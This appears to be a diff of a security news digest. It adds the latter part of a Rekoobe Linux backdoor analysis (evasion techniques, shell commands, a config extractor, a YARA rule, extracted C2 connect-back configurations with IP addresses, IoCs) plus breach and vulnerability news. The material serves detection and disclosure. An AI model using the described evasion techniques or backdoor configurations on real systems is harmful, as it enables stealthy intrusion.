+After that, the malware checks whether /sys/fs/selinux/enforce or /selinux/enforce is present via FUN_00407f01. If so, it opens /proc/self/attr/current, which contains the security context of the process, and writes the first of two unconfined context strings; if the write fails, it tries the second. Writing to that file asks the kernel to change the calling process’s SELinux context. If the kernel accepts the request, the process runs in an unconfined domain, where SELinux applies almost no restrictions to it.
+
+SELinux context change
+
+Daemonization and hidden tmpfs
+
+After the initial setup and argument handling, a fork() system call is made; the parent process exits and the child process calls setsid() and chdir("/"). It then closes file descriptors 0 to 1023. This is done to daemonize the process and prevent terminal output and hangs.
+
+Daemonization
+
+Immediately after closing the file descriptors, the malware calls FUN_00409e8d. This function continues only when the artifact is running as root and the kernel version does not start with 2.4. It selects a random directory inside /usr/share and creates a helper thread (FUN_0040a052), which calls FUN_00410b00. As shown in the figure below, this function calls unshare(CLONE_NEWNS) through syscall() (number 0x110), changes the mount propagation of / with the flags MS_REC and MS_SLAVE (0x84000), and mounts a tmpfs over the selected directory. The default size is 256 MB.
+
+unshare() and mount() calls
+
+The main function then formats the string /var/run/%s.lck with the program’s own name and passes it to FUN_0040fcb7.
+
+Lock socket formatting and creation
+
+This function calls the socket() system call to create an AF_UNIX socket, followed by bind() and listen(). The socket is created in the abstract namespace, so no file is left on disk. Since only one process can bind to this name, the artifact uses it as a lock to guarantee a single running instance.
+
+Creation of the AF_UNIX socket
+
+Network communication
+
+The malware then calls bind() and listen() using the address and port specified in the configuration (0.0.0.0:35895). For each connection returned by accept(), the artifact calls fork() and the new process executes the connection handler (FUN_0040e311). This function calls fork() again and the intermediate process exits.
+
+Listening socket and connection handling
+
+The connection handler function (FUN_0040e311) performs multiple operations, including key derivation for establishing an encrypted connection with the attacker. As shown in the capability analysis, the artifact uses AES and SHA-1. The key derivation is done by FUN_00402770 as shown below. It calculates the SHA-1 hash of the secret found in the configuration concatenated with a 20-byte salt that changes with every message. The first 128 bits of the result are used as the AES key, and the constants 0x36 and 0x5c are the inner and outer pads of an HMAC.
+
+Key derivation
+
+The first message of a session is validated by FUN_00403205. The artifact receives one message and compares its 16 bytes with a constant stored in the data segment at 0x6185d0: d0 43 d3 52 56 39 09 1b 40 6f 8f 6c 23 ea 77 05. If they match, it sends the same constant back to the attacker; otherwise the connection is closed. This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only answers a first message protected with the secret.
+
+Handshake validation
+
+The attacker must initiate communication; the malicious artifact stays in a listening state waiting for connections on the specified port. The figure below shows the main system calls performed during the initialization of the malware up to the listening state:
+
+Malware’s syscalls
+
+Supported commands
+
+After the handshake, the connection handler enters a loop that receives one byte and uses it as a command. To locate this code, we followed the references to openpty() until FUN_0040d1ed, which is called only inside a switch statement of FUN_0040e311. In the decompiled code, the switch uses the received byte minus 3, so case 0 corresponds to command 3. The screenshot and the table below show the cases and the commands supported by the artifact, respectively:
+
+Command switch
+
+Command
+
+Function
+
+Description
+
+3, 4
+
+FUN_0040a1f5
+
+Collects information about the system (kernel version, network interfaces, routing table, process IDs, and the version of the artifact)
+
+5
+
+Inside the handler
+
+Sends SIGUSR1 (user-defined signal) to a process. It is only useful in connect-back mode
+
+6
+
+Inside the handler
+
+Returns the received data (connection test)
+
+7
+
+FUN_0040b1b5
+
+Sends a file from the machine to the attacker
+
+8
+
+FUN_0040b746
+
+Receives a file from the attacker, setting its permissions and timestamps with chmod() and utime()
+
+9
+
+FUN_0040aca6
+
+Connects to another host and relays the traffic (pivoting)
+
+10
+
+FUN_0040bd4a
+
+Opens a raw socket (AF_PACKET) on a network interface, with optional promiscuous mode, to capture and inject packets
+
+11
+
+FUN_0040d1ed
+
+Executes a shell or a single command
+
+12
+
+Inside the handler
+
+Ends the session
+
+The function FUN_0040d1ed (command 11, which is case 8, since 11 − 3 = 8) is responsible for the shell. It creates a pseudo-terminal with openpty(). If the command is empty, an interactive bash shell is executed with the options --noprofile and --norc; otherwise the command is executed with /bin/sh -c. When /bin/sh is not available, /bin/busybox is used instead.
+
+Shell execution
+
+Before executing the shell, the function builds a new set of environment variables. Among them are HISTFILE=/dev/null and an empty PROMPT_COMMAND, which prevent commands from being logged.
+
+Environment variables built on the stack
+
+Similar samples and configuration extraction
+
+We found various samples in the wild with similar configurations. We developed the following Python script to identify and extract their configurations. It enables defenders to inspect suspicious files related to this Rekoobe variant and identify the target process it tries to mimic. Please note that variants found after the publication of this article may require further modifications for the script to work.
+
+#!/usr/bin/env python3 import re import sys data = open(sys.argv[1], "rb").read() found = False for m in re.finditer(rb"\x55\xaa(?=[^\x00])", data): blob = data[m.end():m.end() + 0x200] if data[m.end() + 0x200:m.end() + 0x202] != b"\x55\xaa": continue enc = blob.split(b"\x00", 1)[0] cfg = bytes(b ^ 0xAA for b in enc) if not cfg or not all(32 <= c < 127 for c in cfg): continue found = True text = cfg.decode() print(f"offset : 0x{m.start():x}") print(f"cmdline : {text}") if not found: print("no embedded config found")
+
+The following configurations were identified. Since each sample uses a unique configuration, hunting for these names alone is not a comprehensive approach:
+
+dmisp -p 443 -s 6e1e4094c9ac41f589625f590f3f2d1b -t 194.233.171.63 -d 1140
+
+rpcbin -l tcp:0.0.0.0:8958:120003feb248a00cf323b661786aa587
+
+iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
+
+picl -p 4040 -s a23e0bbca9fbbdf7ef89e2601138cfea
+
+/sbin/auditd -s D2jM4jKzZztE -l 49413 -X 'sleep 120 ; /sbin/iptables -t nat -I PREROUTING 1 -p tcp --sport 1007:1010 -j REDIRECT --to-port 49413 ; /sbin/iptables -I INPUT_imunify360 1 -p tcp --sport 1007:1010 --dport 49413 -j ACCEPT'
+
+nscd -c tcp:172.105.131.142:443:629cf77e0f29841d2e2ef9d093e8ec30 -d 938 -u /usr/sbin/nscd.lock
+
+rpcbind -c tcp:95.179.148.90:443:b6101b08f4014c30b18ae99d7ecff542 -d 600
+
+nsc -p 7110 -s bbb7236bbf57c2ccfab767fe1107fe15
+
+Detecting and terminating Rekoobe in your environment
+
+We developed the following YARA rule for detecting this Rekoobe variant in Linux systems. The rule relies on cleartext strings and hexadecimal patterns. In addition, it was designed to identify both files on disk and running processes.
+
+rule Rekoobe_Variant { meta: description = "Tiny SHell-derived Linux backdoor" author = "Kaspersky Global Emergency Response Team (GERT)" strings: $opt = "s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV" ascii $fmt1 = "%64[^:]:%64[^:]:%u:%64[^:]:%u:%128[^:]" ascii $fmt2 = "%41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s" ascii $lck = "/var/run/%s.lck" ascii $se1 = "system_u:system_r:unconfined_service_t:s0-s0:c0.c1023" ascii $se2 = "/proc/self/attr/current" ascii $glob = "/usr/share/*" ascii // constant used in the auth handshake $chal = { D0 43 D3 52 56 39 09 1B 40 6F 8F 6C 23 EA 77 05 } // unshare(CLONE_NEWNS) --> mov esi,0x20000 ; mov edi,0x110 ; mov eax,0 ; call syscall $unsh = { BE 00 00 02 00 BF 10 01 00 00 B8 00 00 00 00 E8 } // config decoder --> xor eax,0xFFFFFFAA ; mov [rdi],al $xor = { 83 F0 AA 88 07 } condition: ( // file on disk uint32(0) == 0x464C457F and filesize < 500KB and ( $opt or $chal or ( 4 of ($fmt*, $lck, $se*, $glob) and ( $unsh or $xor ) ) ) ) or ( // running process not defined filesize and $opt in (0x400000..0x600000) and ( $chal in (0x600000..0x800000) or $unsh in (0x400000..0x600000) or $xor in (0x400000..0x600000) ) ) }
+
+The rule can be used to hunt for the artifact across the infrastructure by scanning all running processes:
+
+# for pid in $(ps -e -o pid=); do yara -s <rule.yar> "$pid" 2>/dev/null; done
+
+Once a process is identified, the commands below show its information, the original malware file, and the listening port. From a DFIR perspective, consider saving a copy of /proc/<PID>/exe for later malware analysis before killing the process. Preferably, compress the copy into an archive protected with the password “infected“. Use the kill command to terminate the main process and any associated processes identified by the YARA rule:
+
+# ps aux | grep -i <process_name or PID> # ls -l /proc/<PID>/exe # netstat -nlp | grep -i <process_name> # kill -9 <PID>
+
+Since the artifact has no persistence of its own, we also recommend checking additional files modified by the threat actor to maintain persistence, and performing incident response to identify the full scope of the compromise. These include:
+
+/etc/crontab, /etc/cron.d/ and /var/spool/cron/
+
+systemd unit files (/etc/systemd/system/, /usr/lib/systemd/system, ~/.config/systemd/user/)
+
+RC scripts (/etc/rc.local, /etc/rc.d/, /etc/rc.local.d/, /etc/init.d/)
+
+Victimology and attribution
+
+Based on the characteristics of the identified artifacts, they appear to be variants of the open-source Tiny SHell backdoor and the Rekoobe malware. Rekoobe supports reverse shell and bind shell modes, file uploads and downloads, as well as command execution. It also protects C2 communication using authentication and encryption routines such as HMAC-SHA1 and AES-128, with configurations often XOR-encoded.
+
+Another characteristic of Rekoobe is disguising itself as a legitimate process. Previous versions were reported to use /bin/bash and were also deployed alongside the Syslogk Linux kernel rootkit. Rekoobe malware has also been linked to intrusions into servers and to espionage campaigns.
+
+Using public threat intelligence, we were able to identify detections of this malware in the countries shown in the chart below.
+
+Share of Rekoobe and Tiny SHell samples by country, 2025–2026 (download)
+
+Rekoobe is known to be used by APT31. However, since it is derived from open-source software, other threat actors may also use it during their attacks.
+
+Conclusion
+
+The analyzed samples show that a small and well-known code base can still be turned into a stealthy tool. The artifact does not exploit anything by itself, but it hides its configuration, its process name and arguments, and its working directory, and it responds only to someone who knows the secret. For defenders, this means that looking at process names or open ports alone is not enough. Scanning the memory of running processes with the YARA rule provided above, extracting the configuration of any sample found, and investigating how the artifact was started are the most effective ways to identify this threat.
+
+Kaspersky products detect Rekoobe and its variants with the following verdicts: HEUR:Backdoor.Linux.Rekoobe.gen, HEUR:Backdoor.Linux.TinyShell.a and HEUR:Trojan.Linux.Agent.gen.
+
+MITRE ATT&CK mapping
+
+The table below presents the MITRE ATT&CK TTPs identified for this malware.
+
+Tactic
+
+Technique
+
+Technique ID
+
+Execution
+
+Command and Scripting Interpreter: Unix Shell
+
+T1059.004
+
+Stealth
+
+Masquerading: Overwrite Process Arguments
+
+T1036.011
+
+Stealth
+
+Hide Artifacts: Ignore Process Interrupts
+
+T1564.011
+
+Stealth
+
+Obfuscated Files or Information: Encrypted/Encoded File
+
+T1027.013
+
+Stealth
+
+Deobfuscate/Decode Files or Information
+
+T1140
+
+Defense Impairment
+
+Disable or Modify Tools
+
+T1685
+
+Defense Impairment
+
+Prevent Command History Logging
+
+T1690
+
+Command and Control
+
+Encrypted Channel: Symmetric Cryptography
+
+T1573.001
+
+Command and Control
+
+Non-Standard Port
+
+T1571
+
+Exfiltration
+
+Exfiltration Over C2 Channel
+
+T1041
+
+Indicators of compromise
+
+Hashes
+
+b1862e1f31e79fa2388da314f50146761e3a7b64
+
+95cac022787ff610c593d4cf5f903e49f3e4d1da
+
+284e8a0b6b8d5bd7fd657fbe011137914ec1fb61
+
+517a4f1c197b1c757df23a57b85562dd07e13d4e
+
+3f6f9c376c6049131374aaaf2518c91db28501a8
+
+a7a1b6191ca1c39111bc6381e2c9003d38918bcf
+
+86ac9177d8cd0bd02b4a3b010a528c8f4db9d586
+
+254fb4f4ebb48d779dad37c672e26a6b9a67bbf8
+
+ebb9f634ae7fec9b4627b7d33479ea802454e661
+
+2c659f552f54428dc6bc8c7212741e897344b7a0
+
+6f01cd49c559ff36f86ddb79d1833f591f81c9ea
+
+### [The scam invoice that got almost everything right](https://www.helpnetsecurity.com/2026/12/18/ben-skean-360-privacy-family-office-scam/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> We couldn’t attribute the attack, so this is our best assessment, but as far as we can tell every piece of it was publicly available
+
+In this interview with Help Net Security, Ben Skean, Director of Cyber Threat Intelligence at 360 Privacy, walks through a recent scam aimed at the family office of an ultra-high-net-worth family. The attacker sent fake permit invoices tied to a real renovation, using real municipal names, addresses and letterhead.
+
+Skean explains how the attacker likely pieced together the details from a networking profile, business filings, permit records and a licensing directory. He ranks where scammers get personal information and says every employee should take a short pause, then check the request through contact details they already have.
+
+Walk me through a recent scam message that was well made from the attacker’s point of view. What did it get right that a version from five years ago would have gotten wrong?
+
+A recent one we worked involved the family office of an ultra-high-net-worth family. They were renovating one of their residences, and the renovation needed a permit. The family office then got invoices that looked like they came from the municipal planning office, asking for a wire transfer to cover the permit application fees.
+
+Looking at it the way the attacker would, it was well put together. It went to a staff member who had access to funds, at a direct email address that was hard to find. Sending it to the person who pays the bills instead of the principal matters a lot, because that person sees invoices every day and a permit fee wouldn’t look unusual to them. It impersonated real people in municipal leadership and had the correct office locations and addresses. The paperwork was convincing too, with the office’s address, logos and letterhead. The pretext was also a real project. The request lined up with work the family office already knew about and had underway, so there wasn’t much reason for it to stand out. Everything in it was real except the sender and reply address and the payment details.
+
+Five years ago, I’d expect a scam like this to be a generic invoice sent to the principal, with a made-up reason, made-up names and obvious mistakes in the documents or the emails.
+
+It did slip up in a few places. There was urgency and a deadline attached. A real permit office would likely collect the fee a different way. And the reply domain was close to the real municipal office’s domain, but it wasn’t a .gov address.
+
+Where are scammers getting the personal details that make their messages believable? Rank the sources by how often you see them in real cases: breaches, social media, data brokers or something else.
+
+This ranking comes from the cases we’ve worked. We can’t always confirm exactly where a detail came from, so part of it reflects our best assessment.
+
+People-search sites and data brokers
+
+Public records, including business filings, property and permit records, professional directories, and political contribution and voter registration records
+
+Breach data
+
+Social media
+
+Data brokers are at the top because one profile can give someone a name, home address, phone numbers, email addresses and relatives all at once. Public records are close behind, and people tend to forget how much is in them. Breach data is useful to attackers, but a lot of it is old. Social media gets a lot of attention, but in our cases it has usually mattered less than people would assume.
+
+Tell me about a case where the attacker knew something about the target that seemed impossible to know. Where did it turn out they got it?
+
+The case above is a good example. What seemed impossible was that the attacker knew who ran the family’s affairs, and had an email address the staff member thought was private.
+
+We couldn’t attribute the attack, so this is our best assessment, but as far as we can tell every piece of it was publicly available. The staff member’s professional networking profile listed their role and the name of the entity they worked for. The entity’s name was anonymized, but its state business filing linked the staff member back to the family. A professional licensing directory had the staff member’s private email address, and that’s the only place we found it. Permit records and city council meeting notes tied the project to a separate LLC under the principal’s name. The planning office’s own website covered the rest, with logos, addresses and employee names.
+
+None of those would have meant much on its own. Someone had to go looking and put them together.
+
+If reading a message closely no longer catches the scam, what replaces it? What habit would you give every employee?
+
+In this case the invoice itself didn’t give anything away. What gave it away was comparing the sender and reply domain to the city’s actual website.
+
+So I’d tell people to verify any request for money, payment details, a code, a login, access or a change to contact details through a legitimate source, no matter how real it looks or feels.
+
+The habit is to take a tactical pause, then verify the request using contact details you already have or ones you find on the organization’s real website. In the permit case, that would mean looking up the planning office’s number on the city’s website and calling them there. It’s always fine to hang up or not respond and reach back out through those verified channels. Real organizations don’t mind. Scammers do. If the request turns out to be real, you’ve lost a few minutes. For something like a government fee, check the agency’s or locality’s website to see how it takes payment.
+
+Why CISSP matters: See the career impact
+
+### [Three critical VMware vulns allow attackers to execute code on the host](https://www.theregister.com/virtualization/2026/12/18/three-critical-vmware-vulns-allow-attackers-to-execute-code-on-the-host/5317592)
+2026-12-18 · The Register Security
+Evidence: press · single source · full text
+
+> VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host
+
+VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host. CVE-2026-149556 is a 9.3-rated SVGA out-of-bounds memory access vulnerability in the company’s flagship ESX hypervisor and Cloud Foundation suite, plus the Workstation and Fusion desktop hypervisors. It’s the worst of the lot because it’s a VM escape – the worst case scenario in which an attacker with access to a guest VM can execute code on a host. The culprit is a virtual SVGA device, and the flaw is only present in VMs that have 3D graphics enabled. If exploited, a malicious actor with local administrative privileges on a virtual machine could execute code on the host. VMware has updated its software to address the issues. If it’s not possible to install that new code – VMware acknowledges that the pre-holiday timing of its advisory is “not optimal” – users can disable 3D graphics in a VM. VMware warns that doing so “requires a guest operating system reboot for every virtual machine that has 3D graphics enabled.” CVE-2026-149557 only effects Workstation and Fusion. It’s also a 9.3-rated a heap-overflow vulnerability that can facilitate to executing code on the host. The vulnerability is in the Plan 9 Filesystem Protocol, which enables communication between guest and host and is disabled by default. CVE-2026-149558 also earned a 9.3 rating and only impacts Workstation and Fusion. It’s an easier one to handle as it is only present in the VMXNET3 virtual network adapter. No other vNIC has the problem. Also on Thursday, VMware addressed CVE-2026-126533, a 9.9-rated Kubernetes flaw present in its vSphere Supervisor, Data Services Manager, vSphere Kubernetes, Cloud Foundation, vSphere Foundation and VMware Telco Cloud Platform products. The flaw is present in Kubernetes' kube-controller-manager and k8s.io/client-go tools, which expose the garbage collector's privileged service account and grant cluster-wide access across every namespace of an affected cluster and of any Kubernetes clusters it manages. VMware’s products aren’t immune to that, so the Broadcom business unit has recommended mitigation strategies that we can’t see as Virtzilla’s knowledge base articles are only accessible to those with appropriate product licenses. The Kubernetes project advises upgrading to patched versions of kube-controller-manager and k8s.io/client-go v0.37.4. At a guess, VMware offers the same advice, with some details on how to do the upgrade for its products. ®
+
+### [1Password Hack Began With a Fake Job Interview and Led to Customer Account Data Theft](https://thehackernews.com/2026/12/1password-hack-began-with-fake-job.html)
+2026-12-18 · The Hacker News · 1Password
+Evidence: press · single source · full text
+
+> An attacker used a stolen developer token to push unreviewed code to one of 1Password's production services and download customer account records before responders rolled the...
+
+An attacker used a stolen developer token to push unreviewed code to one of 1Password's production services and download customer account records before responders rolled the service back, the password manager said in two reports published yesterday.
+
+The company found no evidence that encrypted vaults or the keys that protect them were accessed or downloaded.
+
+The company disclosed the theft on November 25 and said an employee's corporate GitHub account had been compromised, but not how. The new reports supply the answer, starting with a fake job interview.
+
+The intrusion began on LinkedIn, where a fake recruiter approached one of the company's developers about a backend job at a large European financial technology company and sent a coding exercise. The developer ran it on a personal computer on November 14, and the exercise carried malicious code.
+
+From that computer, "our investigation indicates," the attacker crossed an existing SSH connection to the developer's corporate Linux device and took a GitHub token for the company's internal repositories, the technical report says. The Linux machine was running only part of the required security tooling.
+
+The token was first used on November 17 to list and copy private repositories, two days before any code shipped. Fake coding tests sent by fake recruiters have been used in earlier campaigns against developers, though the company has not attributed this attack to any group.
+
+Merging code at the company required a second person's review. Shipping it did not: tag and release rules were set repository by repository, with gaps, and the deployment pipeline assumed that any release tag pointed to approved code.
+
+On November 19, the attacker tagged their own unreviewed commit as a release, and the pipeline built and deployed it. Five pushes produced three live deployments in 21 minutes, all to one backend service.
+
+The first malicious version went live at 13:46:49 UTC and wrote its first export files one second later, per the timeline in the company's technical analysis. The first files were downloaded via the content delivery network at about 13:53, and responders rolled back the service at 14:11, 24 minutes after the code went live.
+
+Revoking the stolen token did not end the intrusion because the attacker had also rewritten workflows on unprotected branches, causing CI runs to log repository secrets.
+
+Those logs exposed three GitHub App private keys with write access to code and releases, which the attacker turned to after the revocation, the report says, trying 11 times in two minutes to unsuspend one of the Apps. No later release reached production, and the last trace of the attacker's activity is dated November 26.
+
+The attacker has not been identified. The company says several traits of the operation, including its speed, its detailed commit messages, and user agents tied to an AI coding tool called OpenCode, make AI assistance plausible rather than proven.
+
+What Was Taken, and What Was Not
+
+1Password traced the downloads to rows from two database tables, users and file_references, in its U.S. hosting environment. Accounts hosted in its Canadian, European, and other regions were not affected, and not every user record was taken.
+
+The user rows held names, email addresses, language settings, account identifiers, and metadata such as permissions and preferences, along with sign-in material: public keys, Secure Remote Password (SRP) parameters, the non-secret format and identifier at the start of a Secret Key, and tokens used in verification emails. The file rows connect item and vault identifiers and carry no file names or contents.
+
+The last-sign-in timestamps in the stolen rows stopped updating in early 2023, although the company's November disclosure had listed last sign-in times as among the data taken.
+
+The SRP verifier alone cannot sign someone in or read a vault. SRP proves a user's account password and Secret Key without sending either over the network, and neither is ever stored on the company's servers, per its SRP documentation.
+
+In its root cause report, the company writes: "We have concluded that encrypted vaults were not taken." The conclusion rests on its review of access logs, the attacker's activity, and the malicious code itself.
+
+Some rows also held tokens from emailed invitation and recovery links. A token alone cannot open an account, the company says, and it has found no evidence of attempts to abuse the flows that use them.
+
+Completing an invitation or recovery also requires a single sign-on login or a code sent to the user's email, and those codes were lengthened in November from six digits to ten letters and numbers.
+
+A review found no tampering with the web app, the client apps, the browser extensions, the command-line tool, the SCIM Bridge, or software updates, staff wrote in community responses, and no production code-signing or release keys were exposed.
+
+Users do not need to change anything in their accounts under the company's November guidance, but should not act on any unexpected invitation or recovery emails; instead, they should open the official app or website directly.
+
+The company finished notifying affected customers on December 1. It has not said how many users or organizations are affected.
+
+CrowdStrike, the security firm engaged to validate the investigation, was still at work as of yesterday's reports. The company said it has found no evidence so far that contradicts its conclusions and will update the report if that changes.
+
+The fixes, set out in the company's root-cause report, close each gap in turn: inbound remote access to corporate devices, already against company policy, is now blocked by a technical control, and Linux work machines must run the full security stack.
+
+In the pipeline, only approved release automation can create release tags, every change needs pull-request approval, and publishing credentials are now issued per job, tied to reviewed code and a single repository.
+
+For other engineering teams, the gap raises one concrete check: whether every path to production verifies that the exact commit being shipped was reviewed.
+
+Separately, a customer, Mark De Santis, filed a proposed class action against AgileBits Inc., the Toronto company that does business as 1Password, in federal court in Texas on December 2.
+
+The court-stamped class action complaint, hosted by his lawyers, alleges negligence, pleads his own exposure on information and belief, and gives no count of affected people.
+
+In a separate development, any web page opened while a user's vault was unlocked could pull their saved name, email addresses, and the first and last four digits of stored cards from the 1Password browser extension, the security company Terra showed in autofill research published yesterday. The flaw, called 1Leak, is unrelated to the breach.
+
+A demo page measured the extension's hidden autofill menu as its suggestions filtered, guessing one character at a time with a trick from earlier clickjacking research, and the research reports no real-world attacks.
+
+The researchers reported the flaw through a bug bounty program in October, and the company confirmed a page could use the suggestions to infer saved information.
+
+Card digits were fixed on December 1, name matching was removed this week in version 8.12.50.20, and email addresses still leak under default settings, the research says.
+
+An advisory from the company, quoted in the research, says no webpage can access saved information "without interaction with the browser extension's autofill element," which the researchers dispute. The practical fix is to update the extension and turn off the setting that shows emails and usernames in autofill suggestions.
+
 ### [Proactive Leadership Communication as Part of Incident Management, (Fri, Dec 18th)](https://isc.sans.edu/diary/rss/33636)
 2026-12-18 · SANS ISC
 Evidence: press · single source · full text
@@ -1593,43 +2579,43 @@ The open questions are narrow but real. Nobody has measured what the method cost
 
 And whether the AI companies' private findings, the Foundation's unpublished attack, and Zhang's public result share any mathematics remains unanswered in everything published so far.
 
-### [Iran-aligned hackers use destructive UEFI malware on Israeli firm with military ties](https://www.helpnetsecurity.com/2026/12/17/randreaper-uefi-wiper-israeli-firm/)
-2026-12-17 · Help Net Security
+### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
+2026-12-17 · Infosecurity Magazine
 Evidence: press · single source · full text
 
-> On UEFI devices, the plan was to plant the malware on the EFI System Partition, the small section of the disk that holds boot files, in place of the Windows boot manager, so it...
+> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
 
-A suspected Iran-aligned threat actor tried to destroy computers at an Israeli construction and device manufacturing company with a Rust-based UEFI wiper, according to ESET.
+Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
 
-The malware, dubbed RandReaper, goes after UEFI, the firmware that boots a computer and hands control to the operating system. The group behind it, tracked as Rusty Boots, first came onto the researchers’ radar in mid-March 2026, when it hit the same organization with an earlier bootkit-style tool meant to leave its systems inert.
+Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
 
-A smaller target with ties to the army
+The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
 
-“At first glance, the case of the Israeli construction and manufacturing company may initially seem opportunistic; however, closer scrutiny reveals ties to the country’s security ecosystem,” said ESET researcher Martin Smolár, who discovered and analyzed the threat. “The targeted company is neither a major defense contractor nor a critical supplier in Israel’s defense industrial base, but it appears to provide indirect support for Israeli military operations.”
+From Test Results to Build Systems
 
-That support likely made the company a target. ESET connects the attack to Operation Epic Fury, saying that in its context, actors aligned with Tehran probably viewed secondary suppliers to Israel’s defense sector as legitimate prey.
+Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
 
-The operators left their mark on the victim’s computers. A new desktop wallpaper carries Hebrew text that ESET translates as “We do not intend to kill you. Entry to the place is forbidden until further notice.” After the data is gone, the screen shows a short message next to ASCII art of a pig, and errors in the language suggest its author was not a native speaker.
+Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
 
-Wallpaper configured by the installer (Source: ESET)
+The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
 
-“While we could not attribute this activity to any known APT group and despite the fact that we do not typically see Iran-aligned groups targeting pre-OS boot stages, the form and function of the wiper and targeting do align with the malware development capabilities of Iran-aligned groups. Moreover, the imagery and word choice in the Hebrew messages left for the victims suggest that the operation might have been motivated, at least in part, by ideological hostility rather than a sole objective of causing disruption,” Smolár explains. “Thus, we attribute this activity to the group we named Rusty Boots, a suspected Iran-aligned treat actor.”
+According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
 
-A botched deployment
+Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
 
-The dropper, named Outlook_Installer.exe, first checks whether a device uses UEFI or the older legacy BIOS. On BIOS systems it overwrites the disk with zeros and replaces the master boot record with code that displays a message about the destruction after a reboot.
+New Keys and a Review of Releases
 
-On UEFI devices, the plan was to plant the malware on the EFI System Partition, the small section of the disk that holds boot files, in place of the Windows boot manager, so it would launch at the next startup. A bug stopped the dropper from locating that partition. Telemetry later turned up copies of the wiper in odd places, among them a test folder on the C drive, the desktop and the Documents folder, leading the analysts to suspect someone copied it there by hand.
+Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
 
-Once launched, RandReaper overwrites every drive it can reach, fixed or removable, with random data from the CPU, and shows a fake CHKDSK disk-check screen while it works. On a processor that can’t produce such data, it does nothing.
+The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
 
-Open questions
+The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
 
-How the group got into the network or ran the wiper remains unknown. The malware is unsigned, so Secure Boot would normally block it, and the investigation found no sign of a bypass.
+It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
 
-“RandReaper shows that targeting the UEFI boot process does not necessarily require an advanced threat actor or tooling. Its implementation flaws and the fact that the Rusty Boots operators did not even test the installer properly point to a relatively unsophisticated operation, yet one that might still have achieved its destructive objective under the right circumstances. Incidents like this are a reminder of why firmware-level security deserves the same attention we give to the operating system and applications above it,” added Smolár.
+Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
 
-Organizations should turn on Secure Boot, apply firmware updates, retire unsupported hardware and monitor the boot chain and EFI System Partition for changes, the researcher’s team advises. Indicators of compromise and samples are available on ESET’s GitHub repository.
+Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
 
 ### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
 2026-12-17 · Fortinet Threat Research · Secureworks
@@ -1718,44 +2704,6 @@ snowgirl[.]zki[.]lol ingest[.]zki[.]lol 5[.]161[.]217[.]124
 Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
-
-### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
-2026-12-17 · Infosecurity Magazine
-Evidence: press · single source · full text
-
-> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
-
-Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
-
-Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
-
-The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
-
-From Test Results to Build Systems
-
-Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
-
-Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
-
-The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
-
